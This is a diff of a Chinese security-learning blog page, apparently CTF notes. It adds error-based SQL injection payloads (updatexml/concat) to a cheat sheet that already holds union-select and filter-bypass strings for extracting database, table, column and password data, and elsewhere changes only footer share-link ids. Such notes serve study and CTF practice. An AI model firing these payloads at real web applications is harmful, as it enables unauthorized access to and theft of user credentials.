@@ -108,6 +108,13 @@
 <p>爆列</p>
 <p>?id&#x3D;-1’     union select 1,2,group_concat(username,”~”,password) from users       #</p>
 <p>爆flag</p>
+<h2 id="正常的，没有相关过滤的报错注入"><a href="#正常的，没有相关过滤的报错注入" class="headerlink" title="正常的，没有相关过滤的报错注入"></a>正常的，没有相关过滤的报错注入</h2><p>？id&#x3D;1’ and updatexml(1,concat(0x7e, database()),3)#</p>
+<p>爆库</p>
+<p>?search&#x3D;1’    and updatexml(1,concat(0x7e, (select table_name from information_schema.tables where table_schema&#x3D;’库’)),3)    #</p>
+<p>爆表</p>
+<p>?search&#x3D;1‘   and updatexml(1,concat(0x7e, (select group_concat(column_name) from information_schema.columns where table_schema&#x3D;‘库’ and table_name&#x3D;‘表’)),3)   #</p>
+<p>爆列</p>
+<p>?search&#x3D;1’ and updatexml(1,concat(0x7e, (select group_concat(列) from users)),3)   #</p>
 <h2 id="对于空格，-，过滤的报错注入："><a href="#对于空格，-，过滤的报错注入：" class="headerlink" title="对于空格，&#x3D;，过滤的报错注入："></a>对于空格，&#x3D;，过滤的报错注入：</h2><p>所以1’   or(updatexml(1,concat(0x7e,database()),1),1)  #</p>
 <p>爆库</p>
 <p>所以1’  or(updatexml(1,concat(0x7e,(select(group_concat(table_name))from(information_schema.tables)where(table_schema)like”库”)),1),1)    #</p>
@@ -121,12 +128,12 @@
 <p>– 拿前半段 1’    or(updatexml(1,concat(0x7e,(select(group_concat(password))from(H4rDsq1))),1))     # – </p>
 <p>从第 26 位开始取后面剩下的（替换原来 right(password,25)）</p>
 <p> 1’     or(updatexml(1,concat(0x7e,(select(group_concat(substr(password,26))))from(H4rDsq1))),1))   #</p>
-<p>注意先加上‘#的URL编码，再进行复制</p>
+<p><strong>注意先加上‘#的URL编码，再进行复制</strong></p>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/30/%E5%AF%B9%E4%BA%8ESQL%E6%B3%A8%E5%85%A5%E4%B8%AD%E7%9A%84%E5%B8%B8%E8%A7%81%E8%AF%AD%E5%8F%A5/" data-id="cmya3vica0011pgthcdz3569s" data-title="对于SQL注入中的常见语句" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/30/%E5%AF%B9%E4%BA%8ESQL%E6%B3%A8%E5%85%A5%E4%B8%AD%E7%9A%84%E5%B8%B8%E8%A7%81%E8%AF%AD%E5%8F%A5/" data-id="cmya6v0ft00104wthci9134py" data-title="对于SQL注入中的常见语句" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -201,7 +208,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/28/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E9%A2%98%E7%9B%AE/" data-id="cmya3vicb0014pgthaqcu2ngf" data-title="文件包含题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/28/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E9%A2%98%E7%9B%AE/" data-id="cmya6v0fu00144wthfysp3w4o" data-title="文件包含题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -265,7 +272,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E7%9A%84%E4%BC%AA%E4%BB%A3%E7%A0%81%E4%BD%BF%E7%94%A8/" data-id="cmya3vica0013pgthhtia1uw5" data-title="文件包含的伪代码使用" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E7%9A%84%E4%BC%AA%E4%BB%A3%E7%A0%81%E4%BD%BF%E7%94%A8/" data-id="cmya6v0fu00134wth7iri9oc2" data-title="文件包含的伪代码使用" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -362,7 +369,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E7%AE%80%E5%8D%95%E4%BB%8B%E7%BB%8D%E5%8A%A0%E7%AE%80%E5%8D%95%E7%BB%95%E8%BF%87/" data-id="cmya3vicb0015pgthg3kqhi2h" data-title="文件包含漏洞简单介绍加简单绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E7%AE%80%E5%8D%95%E4%BB%8B%E7%BB%8D%E5%8A%A0%E7%AE%80%E5%8D%95%E7%BB%95%E8%BF%87/" data-id="cmya6v0ft00124wthfqm33o9p" data-title="文件包含漏洞简单介绍加简单绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -460,7 +467,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/25/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E9%A2%98%E7%9B%AE/" data-id="cmya3vic7000upgthcry26hbf" data-title="php反序列化的题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/25/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E9%A2%98%E7%9B%AE/" data-id="cmya6v0fs000s4wth7vnp9bcx" data-title="php反序列化的题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -517,7 +524,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/24/phar%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E8%AE%B2%E8%A7%A3/" data-id="cmya3vic3000kpgthegkq9asg" data-title="phar反序列化漏洞讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/24/phar%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E8%AE%B2%E8%A7%A3/" data-id="cmya6v0fr000m4wthhz770c1k" data-title="phar反序列化漏洞讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -561,7 +568,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%BC%95%E7%94%A8%E7%BB%95%E8%BF%87/" data-id="cmya3vic6000rpgth5aa0770l" data-title="php反序列化的引用绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%BC%95%E7%94%A8%E7%BB%95%E8%BF%87/" data-id="cmya6v0fs000r4wth20wm1m2c" data-title="php反序列化的引用绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -607,7 +614,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84weakup%E9%AD%94%E6%9C%AF%E6%96%B9%E6%B3%95%E7%BB%95%E8%BF%87/" data-id="cmya3vic3000npgth5smz4yi0" data-title="php反序列化的weakup魔术方法绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/24/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84weakup%E9%AD%94%E6%9C%AF%E6%96%B9%E6%B3%95%E7%BB%95%E8%BF%87/" data-id="cmya6v0fr000o4wthf6em6sfo" data-title="php反序列化的weakup魔术方法绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -667,7 +674,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/23/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%AD%97%E7%AC%A6%E4%B8%B2%E9%80%83%E9%80%B8/" data-id="cmya3vic6000ppgtha9asegba" data-title="php反序列化的字符串逃逸" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/23/php%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E7%9A%84%E5%AD%97%E7%AC%A6%E4%B8%B2%E9%80%83%E9%80%B8/" data-id="cmya6v0fr000q4wth6govfs79" data-title="php反序列化的字符串逃逸" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -770,7 +777,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/22/php%E7%9A%84%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" data-id="cmya3vic7000tpgth2iwvg9es" data-title="php的反序列化" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/22/php%E7%9A%84%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" data-id="cmya6v0fs000t4wthe0kt4474" data-title="php的反序列化" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
